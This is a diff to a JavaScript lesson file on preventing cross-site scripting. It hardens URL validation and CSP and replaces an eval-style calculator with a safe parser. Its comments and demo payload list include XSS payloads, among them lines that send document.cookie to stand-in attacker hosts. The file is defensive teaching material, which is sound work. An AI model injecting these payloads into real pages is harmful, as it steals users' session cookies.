@@ -15,7 +15,7 @@
  * ❌ VULNERABLE: Direct innerHTML injection
  * 
  * An attacker could input: <img src=x onerror="alert('XSS')">
- * Or: <script>document.location='http://evil.com?cookie='+document.cookie</script>
+ * Or: <script>document.location='https://attacker.invalid?cookie='+document.cookie</script>
  */
 function vulnerableRenderComment(comment) {
     // ❌ NEVER do this with user input!
@@ -83,7 +83,7 @@ function escapeHtml(text) {
  */
 function secureRenderComment(comment) {
     const div = document.createElement('div');
-    // ✅ textContent automatically escapes HTML
+    // ✅ textContent inserts a text node; it does not parse the value as HTML
     div.textContent = comment;
     return div;
 }
@@ -112,11 +112,16 @@ function secureRenderUserCard(user) {
  */
 function secureSetLink(url) {
     const link = document.createElement('a');
+    if (typeof url !== 'string' || url.length > 2048 || /[\u0000-\u0020\u007f\\]/u.test(url)) {
+        link.href = '#';
+        link.textContent = 'Invalid link';
+        return link;
+    }
 
     // ✅ Validate the URL protocol
     try {
         const parsed = new URL(url);
-        const allowedProtocols = ['http:', 'https:', 'mailto:'];
+        const allowedProtocols = ['http:', 'https:'];
 
         if (!allowedProtocols.includes(parsed.protocol)) {
             console.warn('Invalid URL protocol rejected:', parsed.protocol);
@@ -125,6 +130,7 @@ function secureSetLink(url) {
             return link;
         }
 
+        if (parsed.username || parsed.password) throw new Error('Credential-bearing URL');
         link.href = parsed.href;
     } catch (e) {
         link.href = '#';
@@ -139,19 +145,59 @@ function secureSetLink(url) {
 }
 
 /**
- * ✅ SECURE: Safe calculation without eval
+ * Evaluate a small arithmetic grammar without executing JavaScript.
+ * Supports decimal numbers, + - * /, unary signs and parentheses.
+ * Invalid/oversized/deep expressions and non-finite results return NaN.
+ * Floating-point arithmetic is for this lesson, not financial calculations.
  */
 function secureCalculate(expression) {
-    // ✅ Only allow safe mathematical operations
-    const sanitized = expression.replace(/[^0-9+\-*/().]/g, '');
+    if (typeof expression !== 'string' || !expression || expression.length > 512) return NaN;
+    const compact = expression.replace(/\s/gu, '');
+    const tokens = expression.match(/[0-9]+(?:\.[0-9]+)?|\.[0-9]+|[()+*/-]/g) || [];
+    if (!tokens.length || tokens.join('') !== compact) return NaN;
+    let position = 0;
 
-    // Use a safe parser or math library instead of eval
-    // For production, consider using libraries like math.js
+    function finite(value) {
+        if (!Number.isFinite(value)) throw new RangeError('Non-finite result');
+        return value;
+    }
+    function factor(depth) {
+        if (depth > 32) throw new RangeError('Expression too deep');
+        const token = tokens[position++];
+        if (token === '+') return factor(depth + 1);
+        if (token === '-') return -factor(depth + 1);
+        if (token === '(') {
+            const value = sum(depth + 1);
+            if (tokens[position++] !== ')') throw new SyntaxError('Missing closing parenthesis');
+            return value;
+        }
+        if (token === undefined || !/^(?:[0-9]+(?:\.[0-9]+)?|\.[0-9]+)$/.test(token)) {
+            throw new SyntaxError('Expected a number');
+        }
+        return finite(Number(token));
+    }
+    function product(depth) {
+        let value = factor(depth);
+        while (tokens[position] === '*' || tokens[position] === '/') {
+            const operator = tokens[position++];
+            const rhs = factor(depth);
+            value = finite(operator === '*' ? value * rhs : value / rhs);
+        }
+        return value;
+    }
+    function sum(depth) {
+        let value = product(depth);
+        while (tokens[position] === '+' || tokens[position] === '-') {
+            const operator = tokens[position++];
+            const rhs = product(depth);
+            value = finite(operator === '+' ? value + rhs : value - rhs);
+        }
+        return value;
+    }
     try {
-        // Using Function constructor is slightly safer but still risky
-        // Best practice: use a proper expression parser
-        return new Function(`return ${sanitized}`)();
-    } catch (e) {
+        const result = finite(sum(0));
+        return position === tokens.length ? result : NaN;
+    } catch {
         return NaN;
     }
 }
@@ -180,48 +226,28 @@ function secureTemplate(username) {
  * Content-Security-Policy: 
  *   default-src 'self';
  *   script-src 'self';
- *   style-src 'self' 'unsafe-inline';
- *   img-src 'self' data: https:;
+ *   style-src 'self';
+ *   img-src 'self' data:;
  *   font-src 'self';
  *   connect-src 'self' https://api.example.com;
  *   frame-ancestors 'none';
+ *   object-src 'none';
+ *   base-uri 'none';
  *   form-action 'self';
  *   
  * Report violations:
  * Content-Security-Policy-Report-Only: default-src 'self'; report-uri /csp-report
  */
 
-/**
- * ✅ SECURE: Set CSP meta tag programmatically
+/*
+ * Deliver CSP as an HTTP response header before the page runs. A dynamically
+ * inserted meta element cannot retroactively protect scripts already executed,
+ * and meta policies do not support frame-ancestors or report-only mode.
+ *
+ * Rich HTML requires a maintained sanitizer configured for your allowed elements.
+ * This dependency-free demo does not bundle DOMPurify or pretend HTML escaping
+ * implements it. See docs/BEST_PRACTICES.md for the distinction.
  */
-function setCSPMetaTag() {
-    const meta = document.createElement('meta');
-    meta.httpEquiv = 'Content-Security-Policy';
-    meta.content = "default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline';";
-    document.head.appendChild(meta);
-}
-
-// =============================================================================
-// DOMPurify Integration Example
-// =============================================================================
-
-/**
- * ✅ SECURE: Using DOMPurify for sanitization
- * 
- * First, install: npm install dompurify
- * 
- * This is the recommended approach for allowing some HTML while preventing XSS.
- */
-function sanitizeWithDOMPurify(dirtyHtml) {
-    // In a real app:
-    // import DOMPurify from 'dompurify';
-    // return DOMPurify.sanitize(dirtyHtml);
-
-    // Placeholder for demo
-    console.log('In production, use: DOMPurify.sanitize(dirtyHtml)');
-    console.log('Install: npm install dompurify');
-    return escapeHtml(dirtyHtml);  // Fallback to basic escaping
-}
 
 // =============================================================================
 // Attack Demonstrations
@@ -250,7 +276,7 @@ const xssPayloads = [
     '<img src=x onerror="&#97;&#108;&#101;&#114;&#116;(\'XSS\')">',
 
     // Cookie theft
-    '<script>document.location="http://evil.com?c="+document.cookie</script>'
+    '<script>document.location="https://attacker.invalid?c="+document.cookie</script>'
 ];
 
 function demonstrateXSS() {
@@ -263,7 +289,7 @@ function demonstrateXSS() {
         console.log(`  ${i + 1}. ${payload.substring(0, 60)}...`);
     });
 
-    console.log('\n🛡️ How escapeHtml neutralizes attacks:');
+    console.log('\n🛡️ Encoding payloads as HTML text:');
     xssPayloads.slice(0, 3).forEach(payload => {
         console.log(`  Original: ${payload}`);
         console.log(`  Escaped:  ${escapeHtml(payload)}`);
@@ -272,8 +298,8 @@ function demonstrateXSS() {
 
     console.log('\n✅ Key Takeaways:');
     console.log('  1. Use textContent instead of innerHTML');
-    console.log('  2. Escape HTML when you must use innerHTML');
-    console.log('  3. Use DOMPurify for allowing safe HTML subsets');
+    console.log('  2. Encode for the exact output context; prefer textContent');
+    console.log('  3. Use a maintained sanitizer when rich HTML is required');
     console.log('  4. Implement Content Security Policy (CSP)');
     console.log('  5. Validate URLs before using in href/src');
     console.log('  6. Never use eval() with user input');
@@ -294,7 +320,6 @@ if (typeof module !== 'undefined' && module.exports) {
         secureSetLink,
         secureCalculate,
         secureTemplate,
-        sanitizeWithDOMPurify,
         demonstrateXSS
     };
 }
